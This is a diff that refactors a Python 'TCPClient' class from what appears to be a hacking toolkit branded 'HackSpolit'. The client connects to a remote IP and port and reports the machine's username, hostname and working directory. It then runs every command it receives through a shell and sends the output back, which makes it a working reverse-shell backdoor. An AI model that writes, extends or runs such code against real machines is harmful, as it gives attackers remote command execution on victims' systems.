@@ -1,103 +1,109 @@
-"TCPClient - Client-side Scripts"
+from .TCPParent import *
+from .Constants import *
 import socket
 import subprocess
-import os
-import sys
-import time
-import platform
-from colorama import Fore, init
-from typing import Literal
 import json
+import sys
+import os
+from colorama import Fore, init
 init(autoreset=True)
+
+
 __all__ = ['TCPClient']
 
-GREEN_MESSAGE = f"""{Fore.WHITE}[%s] {Fore.LIGHTGREEN_EX}%s
-{Fore.CYAN}
-%s
-"""
-
-INTERNALCOMMAND = ['exit', 'clean']
 
 
-class TCPClient:
-    def __init__(self, IP: str, PORT: str | int) -> None:
-        self._IP = IP
-        self._PORT = int(PORT) if isinstance(PORT, str) else PORT
 
-        self.__socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        self.__socket.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+class TCPClient(TCPParent):
+    def __init__(self, IP: str, PORT: int) -> None:
+        super().__init__(IP, PORT)
+        self.__IP = IP
+        self.__PORT = int(PORT)
+        self.__socket: socket.socket = self.__getVars("__socket")
 
     def listen(self) -> None:
         try:
-            self.__socket.connect((self._IP, self._PORT))
+            self.__socket.connect((self.__IP, self.__PORT))
             current_dir = os.getcwd()
             username = os.getlogin()
             hostname = socket.gethostname()
-            
+
             json_data = json.dumps({
                 "pwd": current_dir,
                 "username": username,
                 "hostname": hostname
             })
-            
+
             self.__socket.send(f"x-t{json_data}".encode())
-            print(GREEN_MESSAGE % ("*", "Connection Successful",
-                                   f"""    {self._IP}:{self._PORT}\n    http://{self._IP}:{self._PORT}"""))
+            sys.stdout.write(generalPrint(
+                "*",
+                "Connection Successful",
+                f"""    {self.__IP}:{self.__PORT}\n    http://{self.__IP}:{self.__PORT}"""
+            ))
 
-            self._handleCommand()
+            self.__handleCommand()
         except ConnectionRefusedError:
-            self.__writeMessage(
-                f"Cannot connect to the Host '{self._IP}:{self._PORT}'. Host Refused to Connect", "error", "ConnectionRefusedError: ")
-            self.__socket.close()
-            sys.exit(1)
+            self.__printErrorAndExit(
+                f"Cannot connect to the Host '{self.__IP}:{self.__PORT}'. Host Refused to Connect",
+                "ConnectionRefusedError",
+            )
         except ConnectionAbortedError:
-            self.__writeMessage(
-                f"Cannot connect to the IP '{self._IP}:{self._PORT}'. Connection Aborted", "error", "ConnectionAbortedError: ")
-            self.__socket.close()
-            sys.exit(1)
+            self.__printErrorAndExit(
+                f"Cannot connect to the IP '{self.__IP}:{self.__PORT}'. Connection Aborted",
+                "ConnectionAbortedError"
+            )
         except ConnectionResetError:
-            self.__writeMessage(
-                f"Cannot connect to the IP '{self._IP}:{self._PORT}'. Connection Reset", "error", "ConnectionResetError: ")
-            self.__socket.close()
-            sys.exit(1)
+            self.__printErrorAndExit(
+                f"Cannot connect to the IP '{self.__IP}:{self.__PORT}'. Connection Reset",
+                "ConnectionResetError"
+            )
         except ConnectionError:
-            self.__writeMessage(
-                f"Cannot connect to the IP '{self._IP}:{self._PORT}'", "error", "ConnectionError: ")
-            self.__socket.close()
-            sys.exit(1)
+            self.__printErrorAndExit(
+                f"Cannot connect to the IP '{self.__IP}:{self.__PORT}'",
+                "ConnectionError"
+            )
         except Exception as e:
-            self.__writeMessage(f"{e}", "error", "Unhandled Error: ")
-            self.__socket.close()
-            sys.exit(1)
+            self.__printErrorAndExit(
+                f"{e}",
+                "Unhandled Error"
+            )
 
-    def _handleCommand(self):
+    def __handleCommand(self):
         while True:
-            response = self.__socket.recv(1024).decode().strip()
+            response = self.read(self.__socket)
             if response:
-                if response.startswith("!"):
-                    response = response.removeprefix("!")
+                if response.strip().startswith("!"):
+                    response = response.lstrip().removeprefix("!")
 
                 if response.lower().strip() in INTERNALCOMMAND:
                     self.__handleInternalCommand(response)
                     continue
-                
-                self.__writeMessage(f"[Received] -> {Fore.CYAN}{response}", "message")
-                self.__handleSystemCommand(response)
+                self.styled_print(
+                    f"{Fore.CYAN}{response}",
+                    "Command Received ->",
+                    "okay",
+                    1
+                )
+                self.__handleClientCommand(response)
 
     def __handleInternalCommand(self, response: str):
         if response.lower() == 'exit':
-            self.__socket.close()
-            print(
-                f"\n{Fore.CYAN}HackSpolit - Keep Thinking outside the Box, Keep Hacking.")
+            self.send("x-exited")
+            self.close()
+            print(self.endingStatement)
             sys.exit(0)
-        if response.lower() == 'clean':
-            print("\033c", end="")
-            self.__sendMessage("Buffer Cleared")
 
-    def __handleSystemCommand(self, response: str):
+        if response.lower() == 'clean':
+            self.terminalClean("clean")
+            self.send("Terminal Buffer Cleared\n")
+
+    def __handleClientCommand(self, response: str):
         if response.startswith("cd") and (response.replace("cd", "").strip() != ''):
-            os.chdir(response.replace("cd", "").strip())
-            self.__sendMessage(os.getcwd())
+            try:
+                os.chdir(response.replace("cd", "").strip())
+                self.send(os.getcwd())
+            except Exception as e:
+                self.send(f"x-error{Fore.LIGHTRED_EX}{e}")
             return
         process = subprocess.Popen(
             response, shell=True, stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
@@ -106,31 +112,41 @@ class TCPClient:
         process.stdout.close()
         process.stderr.close()
         if output != b'':
-            self.__sendMessage(output.decode())
+            self.send(output.decode())
         elif error != b'':
-            self.__sendMessage(f"{Fore.LIGHTRED_EX}{error.decode()}")
+            self.send(f"{Fore.LIGHTRED_EX}{error.decode()}")
         else:
-            self.__sendMessage("  ")
+            self.send(
+                f"{Fore.WHITE}[+] {Fore.GREEN}Execution Successful: {Fore.LIGHTGREEN_EX}Command returns None\n")
 
-    def __sendMessage(self, string: str):
-        bytes_sent = self.__socket.send(string.encode('utf-8'))
-        if bytes_sent == len(string):
-            self.__writeMessage(f"[Sent] -> {Fore.CYAN}{string}\n", "message")
-            return
-        self.__writeMessage(f"Failed to send all the data", "error")
+    def close(self) -> None:
+        try:
+            self.__socket.close()
+        except OSError:
+            ...
 
-    def __writeMessage(self, body: str, status: Literal['message', 'error'], heading="", status_indicator: Literal['[*]', '[+]', '[-]'] = None):
-        method = sys.stdout.write
-        if status == 'message':
-            head_color = Fore.GREEN
-            body_color = Fore.LIGHTGREEN_EX
-            if not status_indicator:
-                status_indicator = "[+]"
-        elif status == 'error':
-            head_color = Fore.RED
-            body_color = Fore.LIGHTRED_EX
-            if not status_indicator:
-                status_indicator = "[-]"
-            method = sys.stderr.write
-        method(
-            f"{Fore.WHITE}{status_indicator} {head_color}{heading}{body_color}{body}\n")
+    def send(self, message: str, printSuccess: bool = False) -> bool:
+        status = super().send(self.__socket, message, printSuccess)
+        if status:
+            self.styled_print(
+                f"{Fore.CYAN}\n{message}",
+                "Response Sent",
+                "okay",
+                1
+            )
+            return True
+        self.styled_print(
+            f"{Fore.CYAN}Failed to send response back.",
+            "Response Failed ->",
+            "error",
+            1
+        )
+        return False
+
+    def __getVars(self, var_name: str, parentID: str = "_TCPParent") -> str:
+        return getattr(self, f"{parentID}{var_name}")
+
+    def __printErrorAndExit(self, message: str, heading: str | None = None) -> None:
+        self.styled_print(message, heading, "error")
+        self.__socket.close()
+        sys.exit(1)
